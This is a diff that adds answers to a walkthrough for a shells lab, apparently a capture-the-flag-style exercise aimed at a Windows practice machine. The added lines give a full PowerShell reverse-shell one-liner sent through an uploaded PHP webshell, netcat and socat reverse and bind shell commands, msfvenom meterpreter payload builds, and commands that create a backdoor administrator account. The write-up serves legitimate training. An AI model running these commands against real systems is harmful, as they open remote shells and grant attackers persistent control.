@@ -102,23 +102,41 @@ For the special bind shell use `socat tcp-l:PORT EXEC:"bash -li",pty,stderr,sigi
 
 ## Switch to the Windows VM. Try uploading and activating the php-reverse-shell. Does this work?
 Enter the IP and upload the reverse-shell we used previously in this task. Submit the shell and start a listener on your device using `nc -lnvp PORT`. Click on the link provided after the submission and you will see that there is an attempt to establish a shell. The shell does not work however.
+
 **No answer needed**
 
 ## Upload a webshell on the Windows target and try to obtain a reverse shell using Powershell.
 If you are using Kali you can use the php-backdoor located at "/usr/share/webshells/php/simple-backdoor.php". After uploading this webshell you can pass commands to the shell by appending "?cmd=command" to the link provided by the windows-machine after the submission of the shell. By starting a listener using `nc -lnvp PORT` and passing the command `powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient("IP",PORT);$s=$client.GetStream();[byte[]]$b=0..65535|%{0};while(($i = $s.Read($b, 0, $b.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($b,0, $i);$sb = (iex $data 2>&1 | Out-String );$sb2=$sb+"PS "+(pwd).Path+"> ";$sbt = ([text.encoding]::ASCII).GetBytes($sb2);$s.Write($sbt,0,$sbt.Length);$s.Flush()};$client.Close()` to the shell you can establish a reverse shell.
+_Note: You should encode the command to an URL-encoded format before using the command to make sure the command is used as intended._
 
 **No answer needed**
 
 ## The webserver is running with SYSTEM privileges. Create a new user and add it to the "administrators" group, then login over RDP or WinRM.
+After your shell is established you can usse `net user NAME PASSWORD /add` to add a new user and `net localgroup Administrators NAME /add` to add the new user to the Administrator-group. On your local device you can use `xfreedp /dynamic-resolution +clipboard /cert:ignore /v:IP /u:NAME /p:'PASSWORD'` to connect to the machine using RDP and the newly created user.
+
 **No answer needed**
 
 ## Experiment using socat and netcat to obtain reverse and bind shells on the Windows Target.
+After logging in using RDP you can run `nc -lnvp PORT` on your device to start a listener and `nc.exe IP PORT -e "cmd.exe"` on the windows-machine to start a reverse shell. For the bind shell run `nc.exe -l -p PORT -e "cmd.exe"` to start a listener on the windows-machine and `nc IP PORT` on your local device.
+
+To use socat you can run `socat tcp-l:PORT -` on your machine and `socat.exe TCP:IP:PORT EXEC:cmd.exe,pipes' on the windows-machine for a reverse-shell or `socat.exe TCP-L:PORT EXEC:cmd.exe,pipes` on the windows machine and `socat tcp:IP:PORT -` on your local device for the bind-shell.
+
+_Note: If you log in with your newly created account you may have an issue to find netcat or socat. In my case even the `where`-command did not work and I had to locate the executables manually in "C:\Tools\". 
+
+2nd Note: Instead of cmd.exe you can also use powershell.exe to get reverse or bind shells using powershell._
+
 **No answer needed**
 
 ## Create a 64bit Windows Meterpreter shell using msfvenom and upload it to the Windows Target. Activate the shell and catch it with multi/handler. Experiment with the features of this shell.
+Create a payload using `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f exe > reverse.exe`. Upload the payload and connect to the machine using RDP. Start a listener using the metasploit multi/handler and the "windows/x64/meterpreter/reverse_tcp"-payload. Set the LHOST and the LPORT option and start the listener. Using RDP locate the uploaded executable and start it to get the shell. After the shell is established you can play around with the features.
+
 **No answer needed**
 
 ## Create both staged and stageless meterpreter shells for either target. Upload and manually activate them, catching the shell with netcat -- does this work?
+To create a stageless reverse shell  use `mfsvenom -p windows/meterpreter_reverse_tcp LHOST=IP LPORT=PORT -f exe > reverse.exe`. Upload the shell to the windows machine. Start a listener using `nc -lnvp PORT`. Use RDP to connect to the machine and execute the shell. You can establish a shell, but 
+your commands are not passed through correctly. _Note: Using meterpreter will result in a working shell_.
+For the bind shell you can use `msfvenom -p windows/meterpreter_bind_tcp RHOST=IP LPORT=PORT -f exe > bind_shell.exe` to create the payload and upload it to the windows-machine. Use RDP connect to the machine, locate the shell and start the executable. On your device use `nc IP PORT` to connect to the shell. However, the shell has the same issues as the reverse-shell.
+
 **No answer needed**
 
 # Linux Practice Box
